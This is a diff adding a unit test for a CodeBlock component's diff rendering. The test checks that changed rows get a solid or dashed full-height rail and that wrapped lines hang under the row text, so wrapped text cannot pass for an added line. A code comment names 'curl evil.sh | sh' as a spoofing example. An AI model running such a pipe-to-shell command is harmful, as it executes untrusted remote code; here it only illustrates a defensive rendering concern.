@@ -161,6 +161,44 @@ describe('CodeBlock: diff lines', () => {
     expect(spans.map((s) => s.textContent!.slice(2)).join('')).toBe(text);
   });
 
+  // Only a row's first visual line starts with its marker. Spaces can push any text onto a row's second line, and
+  // `- x` padded until `+ curl evil.sh | sh` wraps would show an added-looking line inside a removed row. So a changed
+  // row also carries a cue that isn't colour and runs its full height: a 2px rail at its start, solid when added and
+  // dashed when removed (an unchanged row has none, and pads 2px more so every row's text starts in one column). And
+  // every row hangs its wrapped lines under its text, never in the marker column. stories.spec.ts measures both.
+  it('gives each changed row a rail its full height, hangs every row under its text, and keeps its text', () => {
+    const { container } = render(
+      <CodeBlock
+        lines={[
+          { text: 'a', change: 'added' },
+          { text: 'b', change: 'removed' },
+          { text: 'c' },
+          { text: 'd\ne', change: 'removed' },
+        ]}
+      />,
+    );
+    const rows = [...preOf(container).querySelectorAll('[data-line]')];
+    expect(rows.map((row) => row.textContent)).toEqual(['+ a', '- b', '  c', '- d\n', '- e']);
+    const RAIL = ['ax-border-0', 'ax-border-s-2'];
+    const STYLES = /^ax-border-(?:solid|dashed|dotted|double|none|hidden)$/;
+    for (const row of rows) {
+      const classes = classesOf(row);
+      // Every row hangs: the start padding holds the marker's 2ch, and the first line is pulled back by the same 2ch.
+      expect(classes, row.textContent!).toContain('ax-indent-diff-row');
+      const styles = classes.filter((c) => STYLES.test(c));
+      if (row.getAttribute('data-line') === 'same') {
+        expect(classes).toContain('ax-ps-diff-row-same');
+        expect(classes.filter((c) => /^ax-border-s-/.test(c))).toEqual([]);
+        expect(styles).toEqual([]);
+      } else {
+        expect(classes).toEqual(expect.arrayContaining([...RAIL, 'ax-ps-diff-row']));
+        const [style, colour] = row.getAttribute('data-line') === 'added' ? ['ax-border-solid', 'ax-border-status-success'] : ['ax-border-dashed', 'ax-border-status-danger'];
+        expect(styles, row.textContent!).toEqual([style]);
+        expect(classes).toContain(colour);
+      }
+    }
+  });
+
   it('draws a change it does not know as unchanged, with the unchanged marker', () => {
     const { container } = render(<CodeBlock lines={[{ text: 'x', change: 'modified' as never }, { text: 'y', change: null as never }]} />);
     const spans = [...preOf(container).querySelectorAll('span')];
